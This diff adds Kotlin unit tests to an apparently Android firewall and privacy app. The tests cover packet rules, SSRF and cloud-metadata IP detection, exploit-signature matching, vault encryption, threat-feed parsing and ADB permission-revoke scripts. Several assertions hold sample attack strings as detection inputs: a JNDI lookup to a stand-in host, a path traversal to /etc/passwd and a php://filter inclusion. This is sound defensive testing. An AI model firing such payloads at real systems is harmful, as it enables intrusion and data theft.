@@ -1104,4 +1104,274 @@ class ExampleUnitTest {
         assertTrue(toDelete.any { it.uriString == dupCopy1.uriString })
         assertTrue(toDelete.any { it.uriString == dupCopy2.uriString })
     }
+
+    @Test
+    fun v4_paymentShield_livestreamAntiCut_and_coupledBgTrackers() {
+        val evaluator = RuleEvaluator()
+        val wifiNet = ActiveNetworkState(
+            transport = ActiveTransport.WIFI,
+            isScreenOn = true,
+            foregroundPackage = "com.bank.upi"
+        )
+        val payRule = AppRuleEntity(
+            packageName = "com.bank.upi",
+            uid = 11001,
+            appName = "Bank UPI",
+            isSystemApp = false,
+            allowWifi = true,
+            allowForeground = true,
+            allowBackground = true,
+            isPaymentApp = true
+        )
+        val streamRule = AppRuleEntity(
+            packageName = "tv.twitch.android.app",
+            uid = 11002,
+            appName = "Twitch Live",
+            isSystemApp = false,
+            allowWifi = true,
+            allowForeground = true,
+            allowBackground = false,
+            allowScreenOff = false,
+            isLivestreamSafe = true
+        )
+
+        // 1. Payment Shield Quick Mode blocks HTTP 80, QUIC UDP 443, STUN UDP 19302, and Background leaks
+        val payPrefs = FirewallPreferences(paymentShieldMode = true, blockQuicUdp443 = false, blockPlaintextHttp = false)
+        val http80 = ParsedPacket(
+            ipVersion = 4, protocolNumber = 6, protocolName = "TCP",
+            sourceIp = "10.215.173.1", destIp = "93.184.216.34",
+            sourcePort = 51000, destPort = 80,
+            headerLength = 20, payloadOffset = 40, payloadLength = 20, totalLength = 60
+        )
+        val payHttpEval = evaluator.evaluatePacket(
+            uid = 11001, rule = payRule, packet = http80, prefs = payPrefs,
+            net = wifiNet, endpoints = emptyList(), dnsBlocklist = emptyList()
+        )
+        assertEquals(PacketDecision.PORT_HARDENING_BLOCKED, payHttpEval.decision)
+        assertEquals("PAYMENT_CLEARTEXT", payHttpEval.threatCategory)
+
+        val quicPkt = http80.copy(protocolNumber = 17, protocolName = "UDP", destPort = 443)
+        val payQuicEval = evaluator.evaluatePacket(
+            uid = 11001, rule = payRule, packet = quicPkt, prefs = payPrefs,
+            net = wifiNet, endpoints = emptyList(), dnsBlocklist = emptyList()
+        )
+        assertEquals("PAYMENT_QUIC", payQuicEval.threatCategory)
+
+        val payBgEval = evaluator.evaluatePacket(
+            uid = 11001, rule = payRule, packet = http80.copy(destPort = 443), prefs = payPrefs,
+            net = wifiNet.copy(foregroundPackage = "com.other.app"), endpoints = emptyList(), dnsBlocklist = emptyList()
+        )
+        assertEquals(PacketDecision.BLOCKED, payBgEval.decision)
+
+        // 2. Livestream Anti-Cut preserves QUIC UDP 443, high PPS media bursts, and Night-Guard background playback
+        val streamPrefs = FirewallPreferences(
+            livestreamAntiCutEnabled = true,
+            blockQuicUdp443 = true,
+            blockStunWebRtcLeaks = true,
+            ddosProtectionEnabled = true,
+            ddosPpsThreshold = 5,
+            nightScheduleEnabled = true,
+            nightStartHour = 0,
+            nightEndHour = 23
+        )
+        val streamBgNet = wifiNet.copy(foregroundPackage = "com.other.app")
+        var streamLastDecision = PacketDecision.ALLOWED
+        val now = System.currentTimeMillis()
+        repeat(15) {
+            streamLastDecision = evaluator.evaluatePacket(
+                uid = 11002, rule = streamRule, packet = quicPkt, prefs = streamPrefs,
+                net = streamBgNet, endpoints = emptyList(), dnsBlocklist = emptyList(),
+                nowMs = now, hourOfDay = 2
+            ).decision
+        }
+        assertEquals(PacketDecision.ALLOWED, streamLastDecision)
+
+        // 3. Coupled Background Tracker Auto-Block activates whenever strict/block mode is ON
+        val uncoupledPrefs = FirewallPreferences(
+            blockBackgroundTrackersGlobal = false,
+            autoBlockBgTrackersWithStrictMode = true,
+            isLockdownMode = false,
+            lockAllMobileData = false,
+            lockSim1Global = false,
+            lockSim2Global = false,
+            adBlockerGlobalEnabled = false
+        )
+        assertFalse(uncoupledPrefs.isEffectiveBgTrackersBlocked())
+        val coupledLockdownPrefs = uncoupledPrefs.copy(isLockdownMode = true)
+        assertTrue(coupledLockdownPrefs.isEffectiveBgTrackersBlocked())
+        val coupledRule = AppRuleEntity(
+            packageName = "com.any.app", uid = 11003, appName = "AnyApp", isSystemApp = false,
+            blockBackgroundTrackers = false
+        )
+        val (bgTrackerBlocked, _) = evaluator.evaluateAppBlockedForCurrentNetwork(
+            coupledRule,
+            uncoupledPrefs.copy(lockSim1Global = true),
+            ActiveNetworkState(transport = ActiveTransport.CELLULAR, simSlot = SimSlot.SIM_1)
+        )
+        assertTrue(bgTrackerBlocked)
+    }
+
+    @Test
+    fun v4_ipv6MappedSsrf_exploitPayloads_vaultCrypto_cloudFeedParser_and_thumbnailsCleaner() {
+        // 1. IPv4-mapped IPv6 bypass & Cloud Metadata SSRF detection
+        assertTrue(PacketInspector.isPrivateOrMetadataIp("::ffff:192.168.1.50"))
+        assertTrue(PacketInspector.isPrivateOrMetadataIp("::ffff:169.254.169.254"))
+        assertTrue(PacketInspector.isCloudMetadataIp("::ffff:169.254.169.254"))
+        assertTrue(PacketInspector.isCloudMetadataIp("fd00:ec2::254"))
+        assertFalse(PacketInspector.isPrivateOrMetadataIp("93.184.216.34"))
+
+        // 2. Multi-stack exploit signatures (PHP / .NET / JNDI / LFI)
+        assertNotNull(PacketInspector.inspectUrlOrPayloadForExploit("GET /?file=php://filter/convert.base64-encode HTTP/1.1"))
+        assertNotNull(PacketInspector.inspectUrlOrPayloadForExploit("POST /login.aspx __VIEWSTATE=wEPDwUK"))
+        assertNotNull(PacketInspector.inspectUrlOrPayloadForExploit("User-Agent: \${jndi:ldap://evil.test/a}"))
+        assertNotNull(PacketInspector.inspectUrlOrPayloadForExploit("GET /../../etc/passwd HTTP/1.1"))
+
+        // 3. VaultCrypto AES-256-GCM encrypt/decrypt round-trip + password generator & meter
+        val secret = "SuperS3cure!Pass#2026"
+        val encrypted = com.example.data.local.VaultCrypto.encrypt(secret, contextSeed = "unit_test_seed")
+        assertTrue(encrypted.startsWith("v1:"))
+        assertFalse(encrypted.contains(secret))
+        assertEquals(secret, com.example.data.local.VaultCrypto.decrypt(encrypted, contextSeed = "unit_test_seed"))
+
+        val generated = com.example.data.local.VaultCrypto.generateStrongPassword(length = 22)
+        assertEquals(22, generated.length)
+        assertTrue(com.example.data.local.VaultCrypto.evaluatePasswordStrength(generated) >= 85)
+        assertTrue(com.example.data.local.VaultCrypto.evaluatePasswordStrength("12345") <= 35)
+
+        // 4. CloudThreatUpdater parser supports hosts, Adblock, and plain lists while filtering localhost
+        val sampleFeed = """
+            # Comment line
+            0.0.0.0 malware.example.org
+            127.0.0.1 localhost
+            ||phishing-login.example.net^
+            c2-beacon.bad.org
+            bad.local
+        """.trimIndent()
+        val parsed = com.example.vpn.CloudThreatUpdater.parseHostFeedLines(sampleFeed)
+        assertEquals(listOf("malware.example.org", "phishing-login.example.net", "c2-beacon.bad.org"), parsed)
+
+        // 5. SafeStorageCleanerEngine classifies .thumbnails, .Statuses, and .tmp under THUMBNAILS_TEMP
+        assertEquals(
+            CleanerCategory.THUMBNAILS_TEMP,
+            SafeStorageCleanerEngine.classifyCleanerCategory("DCIM/.thumbnails", ".thumbdata4--123", 12_000_000L)
+        )
+        assertEquals(
+            CleanerCategory.THUMBNAILS_TEMP,
+            SafeStorageCleanerEngine.classifyCleanerCategory("Download", "partial_update.tmp", 500_000L)
+        )
+    }
+
+    @Test
+    fun v5_cloudUrlAndSha256Feeds_permissionRiskScoring_and_adbRevokeScript() {
+        // 1. OpenPhish / URLhaus-style full URLs with paths & ports extract clean domains safely
+        val mixedUrlFeed = """
+            ! Adblock header
+            https://evil-phish-portal.example.com/login/auth.php?id=99
+            http://payload-drop.bad.org:8443/stage2.apk
+            ||adblock-c2.example.net^
+            0.0.0.0 hosts-malware.example.org
+        """.trimIndent()
+        val parsedHosts = com.example.vpn.CloudThreatUpdater.parseHostFeedLines(mixedUrlFeed)
+        assertEquals(
+            listOf(
+                "evil-phish-portal.example.com",
+                "payload-drop.bad.org",
+                "adblock-c2.example.net",
+                "hosts-malware.example.org"
+            ),
+            parsedHosts
+        )
+
+        // 2. Abuse.ch MalwareBazaar SHA-256 feed parser extracts valid 64-hex digests and skips comments/noise
+        val shaFeed = """
+            ################################################################
+            # MalwareBazaar recent malware samples (SHA256)
+            275A021BBFB6489E54D471899F7DB9D1663FC695EC2FE2A2C4538AABF651FD0F
+            not_a_hash_123
+            aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # inline comment
+            275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f
+        """.trimIndent()
+        val parsedHashes = com.example.vpn.CloudThreatUpdater.parseSha256FeedLines(shaFeed)
+        assertEquals(
+            listOf(
+                "275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f",
+                "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+            ),
+            parsedHashes
+        )
+
+        // 3. AppPermissionsEngine privacy risk scoring and ADB/Shizuku script generation + Core OS safety guard
+        val camEntry = com.example.data.model.AppPermissionEntry(
+            permissionName = android.Manifest.permission.CAMERA,
+            shortLabel = "Camera",
+            description = "Camera",
+            domain = com.example.data.model.PermissionDomain.CAMERA_MIC,
+            isOsGranted = true,
+            userAllowed = false, // unchecked by user -> hasOsDrift == true
+            isDangerousOrSpecial = true,
+            isSpecialAppOp = false
+        )
+        val overlayEntry = com.example.data.model.AppPermissionEntry(
+            permissionName = android.Manifest.permission.SYSTEM_ALERT_WINDOW,
+            shortLabel = "Draw Over Apps",
+            description = "Overlay",
+            domain = com.example.data.model.PermissionDomain.SPECIAL_ELEVATED,
+            isOsGranted = true,
+            userAllowed = false,
+            isDangerousOrSpecial = true,
+            isSpecialAppOp = true
+        )
+        val internetEntry = com.example.data.model.AppPermissionEntry(
+            permissionName = android.Manifest.permission.INTERNET,
+            shortLabel = "Full Internet",
+            description = "Net",
+            domain = com.example.data.model.PermissionDomain.NETWORK_IDENTITY,
+            isOsGranted = true,
+            userAllowed = false,
+            isDangerousOrSpecial = false,
+            isSpecialAppOp = false
+        )
+
+        assertTrue(camEntry.hasOsDrift)
+        assertTrue(overlayEntry.hasOsDrift)
+
+        val unblockedScore = com.example.tools.AppPermissionsEngine.computePrivacyRiskScore(
+            entries = listOf(camEntry, overlayEntry),
+            isSideloaded = true,
+            isNetworkBlocked = false
+        )
+        val blockedScore = com.example.tools.AppPermissionsEngine.computePrivacyRiskScore(
+            entries = listOf(camEntry, overlayEntry),
+            isSideloaded = true,
+            isNetworkBlocked = true
+        )
+        assertTrue(unblockedScore > blockedScore)
+        assertTrue(unblockedScore in 40..100)
+
+        val normalAppProfile = com.example.data.model.AppPermissionProfile(
+            packageName = "com.sketchy.camera",
+            appName = "Sketchy Cam",
+            isSystemApp = false,
+            isCriticalCoreOs = false,
+            installerLabel = "Sideloaded / ADB",
+            isSideloaded = true,
+            isNetworkBlocked = false,
+            isAppLocked = false,
+            privacyRiskScore = unblockedScore,
+            entries = listOf(camEntry, overlayEntry, internetEntry)
+        )
+        val coreOsProfile = normalAppProfile.copy(
+            packageName = "com.android.systemui",
+            appName = "System UI",
+            isSystemApp = true,
+            isCriticalCoreOs = true
+        )
+
+        val adbCmds = com.example.tools.AppPermissionsEngine.buildAdbRevokeScript(listOf(normalAppProfile, coreOsProfile))
+        assertEquals(2, adbCmds.size)
+        assertTrue(adbCmds.contains("adb shell pm revoke com.sketchy.camera android.permission.CAMERA"))
+        assertTrue(adbCmds.contains("adb shell appops set com.sketchy.camera SYSTEM_ALERT_WINDOW deny"))
+        assertFalse(adbCmds.any { it.contains("com.android.systemui") })
+    }
 }
+
